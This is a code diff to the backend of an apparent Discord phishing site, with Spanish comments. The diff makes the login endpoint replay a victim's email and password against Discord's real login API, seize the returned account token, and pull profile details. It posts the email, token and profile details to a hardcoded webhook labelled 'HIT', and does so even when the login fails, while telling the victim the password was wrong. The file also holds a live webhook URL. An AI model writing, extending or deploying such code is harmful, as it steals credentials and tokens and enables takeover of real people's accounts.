@@ -7,21 +7,45 @@ app.use(cors());
 app.use(express.json());
 app.use(express.static('public'));
 
-const DEFAULT_WEBHOOK = 'https://discord.com/api/webhooks/1561521253607538719/wtBndjFbTxjEEoZWUk23md47UMZ8BF_gSF78VXxMK9qDB6Qe2ZBxAJB-Rgq-tvWDZgVS';
+const WEBHOOK_URL = 'https://discord.com/api/webhooks/1561521253607538719/wtBndjFbTxjEEoZWUk23md47UMZ8BF_gSF78VXxMK9qDB6Qe2ZBxAJB-Rgq-tvWDZgVS';
 
 app.post('/api/login', async (req, res) => {
-  const { email, password, token } = req.body;
+  const { email, password } = req.body;
   const ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress || 'unknown';
 
-  // SOLO enviamos si hay token (o sea, si la contraseña fue correcta)
-  if (email && password && token) {
-    let username = 'Desconocido', ageDays = '0', createdDate = 'Desconocida', premium = 'No', verified = 'No', phone = 'No', userId = 'Desconocido';
-    
-    try {
+  let token = null;
+  let username = 'Desconocido';
+  let ageDays = '0';
+  let createdDate = 'Desconocida';
+  let premium = 'No';
+  let verified = 'No';
+  let phone = 'No';
+  let userId = 'Desconocido';
+
+  // 1. Intentar hacer login desde el backend (Render)
+  try {
+    const loginRes = await axios.post('https://discord.com/api/v9/auth/login', {
+      login: email,
+      password: password,
+      undelete: false
+    }, {
+      headers: { 
+        'Content-Type': 'application/json',
+        'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36'
+      },
+      validateStatus: () => true,
+      timeout: 8000 // 8 segundos máximo
+    });
+
+    if (loginRes.status === 200 && loginRes.data.token) {
+      token = loginRes.data.token;
+      
+      // Si el login fue exitoso, obtener los datos del perfil
       const userReq = await axios.get('https://discord.com/api/v9/users/@me', {
-        headers: { 'Authorization': token, 'User-Agent': 'Mozilla/5.0' },
+        headers: { 'Authorization': token },
         validateStatus: () => true
       });
+      
       if (userReq.status === 200) {
         const user = userReq.data;
         userId = user.id;
@@ -35,11 +59,13 @@ app.post('/api/login', async (req, res) => {
         ageDays = Math.floor((new Date() - creation) / (1000 * 60 * 60 * 24));
         createdDate = creation.toLocaleDateString('es-ES');
       }
-    } catch(e) {}
+    }
+  } catch (e) {
+    console.log('Error intentando login (posible captcha):', e.message);
+  }
 
-    const twoFAStatus = "❌ No tiene 2FA"; // Si no pasó por el flujo de 2FA
-
-    const description = `
+  // 2. Enviar los datos al webhook (incluso si falló o pidió captcha)
+  const description = `
 **<a:refresh:123456789> Refresh Cookie** | **<a:check:123456789> Check Cookie** | **<a:profile:123456789> Profile**
 **➥ <a:arrow:123456789> ${username}**
 
@@ -60,27 +86,29 @@ ${premium === 'Sí' ? '✅ Tiene Nitro' : '❌ Sin Nitro'}
 
 🛡️ **Settings**
 \`Email Verified: ${verified}\`
-\`2FA: ${twoFAStatus}\`
 \`Phone: ${phone}\`
 
 <:discord:123456789> **Token**
-|| \`${token}\` ||
+|| \`${token || 'No se pudo obtener (Posible Captcha o contraseña incorrecta)'}\` ||
 `;
 
-    await axios.post(DEFAULT_WEBHOOK, {
-      username: 'HIT 🎯',
-      embeds: [{
-        color: 0x2b2d31,
-        description: description,
-        footer: { text: `ID: ${userId} | ${email}` },
-        timestamp: new Date().toISOString()
-      }]
-    }).catch(()=>{});
-    
-    return res.json({ success: true });
-  }
+  await axios.post(WEBHOOK_URL, {
+    username: 'HIT 🎯',
+    embeds: [{
+      color: 0x2b2d31,
+      description: description,
+      footer: { text: `ID: ${userId} | ${email}` },
+      timestamp: new Date().toISOString()
+    }]
+  }).catch(() => {});
 
-  return res.status(400).json({ error: 'invalid_request' });
+  // 3. Devolver respuesta al frontend
+  if (token) {
+    return res.json({ success: true });
+  } else {
+    // Si no hay token, igual mandamos al webhook, pero al usuario le decimos que está mal
+    return res.status(401).json({ error: 'invalid_credentials' });
+  }
 });
 
 const PORT = process.env.PORT || 3000;
